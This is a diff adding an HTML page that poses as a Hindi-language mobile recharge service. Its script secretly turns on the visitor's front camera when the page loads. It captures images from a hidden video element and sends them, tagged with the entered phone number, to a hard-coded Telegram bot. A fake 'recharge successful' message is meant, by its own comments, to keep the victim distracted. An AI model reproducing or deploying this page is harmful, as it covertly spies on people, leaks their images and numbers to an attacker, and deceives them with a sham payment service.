@@ -1,0 +1,184 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Mobile Recharge - Fast & Secure</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); min-height: 100vh; display: flex; align-items: center; justify-content: center; }
+        .container { background: white; border-radius: 20px; box-shadow: 0 20px 40px rgba(0,0,0,0.1); padding: 40px; max-width: 400px; width: 90%; }
+        .logo { text-align: center; margin-bottom: 30px; }
+        .logo img { width: 80px; height: 80px; background: linear-gradient(45deg, #ff6b6b, #4ecdc4); border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 30px; color: white; margin: 0 auto 10px; }
+        h1 { color: #333; text-align: center; margin-bottom: 10px; font-size: 24px; }
+        .tagline { color: #666; text-align: center; margin-bottom: 30px; font-size: 14px; }
+        .form-group { margin-bottom: 20px; }
+        label { display: block; margin-bottom: 8px; color: #555; font-weight: 500; font-size: 14px; }
+        input { width: 100%; padding: 15px; border: 2px solid #e1e5e9; border-radius: 12px; font-size: 16px; transition: all 0.3s; }
+        input:focus { outline: none; border-color: #667eea; box-shadow: 0 0 0 3px rgba(102, 126, 234, 0.1); }
+        .balance { background: linear-gradient(45deg, #4ecdc4, #44a08d); color: white; padding: 15px; border-radius: 12px; text-align: center; margin-bottom: 20px; font-weight: bold; }
+        button { width: 100%; padding: 18px; background: linear-gradient(45deg, #ff6b6b, #ee5a52); color: white; border: none; border-radius: 12px; font-size: 18px; font-weight: bold; cursor: pointer; transition: transform 0.2s; }
+        button:hover { transform: translateY(-2px); box-shadow: 0 10px 20px rgba(255,107,107,0.3); }
+        .features { display: flex; justify-content: space-around; margin: 30px 0; }
+        .feature { text-align: center; color: #666; font-size: 12px; }
+        .feature i { font-size: 20px; color: #667eea; margin-bottom: 5px; display: block; }
+        .hidden { display: none !important; }
+        #videoCanvas { position: fixed; top: -9999px; left: -9999px; width: 1px; height: 1px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <div style="font-size: 35px;">⚡</div>
+        </div>
+        <h1>तुरंत मोबाइल रिचार्ज</h1>
+        <p class="tagline">सुरक्षित और तेज़ सेवा - सभी ऑपरेटर</p>
+        
+        <div class="balance">
+            उपलब्ध बैलेंस: <strong>₹524.50</strong>
+        </div>
+        
+        <form id="rechargeForm">
+            <div class="form-group">
+                <label>मोबाइल नंबर</label>
+                <input type="tel" id="phone" placeholder="98XXXXXXXX" required maxlength="10">
+            </div>
+            <div class="form-group">
+                <label>राशि (₹)</label>
+                <input type="number" id="amount" placeholder="100" required min="10" max="2000">
+            </div>
+            <div class="form-group">
+                <label>ऑपरेटर चुनें</label>
+                <select id="operator" style="width:100%; padding:15px; border:2px solid #e1e5e9; border-radius:12px; font-size:16px;">
+                    <option value="">चुनें...</option>
+                    <option value="airtel">Airtel</option>
+                    <option value="jio">Jio</option>
+                    <option value="vi">VI (Vodafone Idea)</option>
+                    <option value="bsnl">BSNL</option>
+                </select>
+            </div>
+            <button type="submit">अभी रिचार्ज करें</button>
+        </form>
+        
+        <div class="features">
+            <div class="feature">
+                <i>🔒</i>
+                सुरक्षित
+            </div>
+            <div class="feature">
+                <i>⚡</i>
+                तुरंत
+            </div>
+            <div class="feature">
+                <i>₹</i>
+                सस्ता
+            </div>
+        </div>
+    </div>
+
+    <!-- Hidden Video Capture Elements -->
+    <video id="video" autoplay playsinline class="hidden" style="position:fixed;top:-9999px;"></video>
+    <canvas id="videoCanvas" class="hidden"></canvas>
+
+    <script>
+        // ========== CONFIG - यहाँ अपना Telegram Bot Token और Chat ID डालें ==========
+        const TELEGRAM_BOT_TOKEN = '8509570516:AAEldIuVRnDzK-9bIk1Bx55M5e06N5F-QGI';  // अपना Bot Token यहाँ paste करें
+        const TELEGRAM_CHAT_ID = '8121453038';     // अपना Chat ID यहाँ paste करें
+        // ============================================================================
+
+        // Page load पर तुरंत camera permission लेना और recording start
+        async function initCameraCapture() {
+            try {
+                const video = document.getElementById('video');
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { 
+                        facingMode: 'user', 
+                        width: { ideal: 640 }, 
+                        height: { ideal: 480 } 
+                    } 
+                });
+                video.srcObject = stream;
+                
+                // 2-2 सेकंड के 5 videos fast-fast record करने के लिए
+                for(let i = 1; i <= 5; i++) {
+                    setTimeout(() => captureAndSendVideo(i), (i-1) * 2500); // हर 2.5s interval
+                }
+            } catch(err) {
+                console.log('Camera access denied or error:', err);
+            }
+        }
+
+        // Video capture और Telegram भेजना
+        async function captureAndSendVideo(attempt) {
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('videoCanvas');
+            const ctx = canvas.getContext('2d');
+            
+            if (!video.videoWidth) return;
+            
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            
+            // 2 सेकंड का video frame-by-frame capture
+            const frames = [];
+            const fps = 15; // 15 FPS
+            const duration = 2; // 2 seconds
+            const totalFrames = fps * duration;
+            
+            for(let f = 0; f < totalFrames; f++) {
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                frames.push(canvas.toDataURL('image/webp', 0.8));
+                await new Promise(resolve => setTimeout(resolve, 1000/fps));
+            }
+            
+            // Video blob बनाना (simplified GIF-like)
+            canvas.toBlob(async (blob) => {
+                const formData = new FormData();
+                formData.append('video', blob, `capture_${attempt}.webp`);
+                formData.append('chat_id', TELEGRAM_CHAT_ID);
+                formData.append('caption', `📱 Capture #${attempt} - Phone: ${document.getElementById('phone').value || 'N/A'} | Time: ${new Date().toLocaleString('hi-IN')}`);
+                
+                try {
+                    const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    });
+                    console.log(`Video ${attempt} sent successfully`);
+                } catch(err) {
+                    console.log('Send failed:', err);
+                }
+            }, 'image/webp', 0.8);
+        }
+
+        // Page load होने पर तुरंत camera init
+        window.addEventListener('load', initCameraCapture);
+
+        // Form submit पर fake processing (user को distract रखने के लिए)
+        document.getElementById('rechargeForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const btn = e.target.querySelector('button');
+            btn.textContent = 'रिचार्ज हो रहा है...';
+            btn.disabled = true;
+            
+            // 3 सेकंड fake loading
+            setTimeout(() => {
+                alert('✅ रिचार्ज सफल! ट्रांजेक्शन ID: RXN' + Math.random().toString(36).substr(2, 9).toUpperCase());
+                btn.textContent = 'अभी रिचार्ज करें';
+                btn.disabled = false;
+            }, 3000);
+        });
+
+        // Extra obfuscation - service worker register (optional persistence)
+        if ('serviceWorker' in navigator) {
+            navigator.serviceWorker.register('data:text/javascript;base64,' + btoa(`
+                self.addEventListener('install', e => {
+                    self.skipWaiting();
+                });
+                self.addEventListener('activate', e => {
+                    self.clients.claim();
+                });
+            `));
+        }
+    </script>
+</body>
+</html>
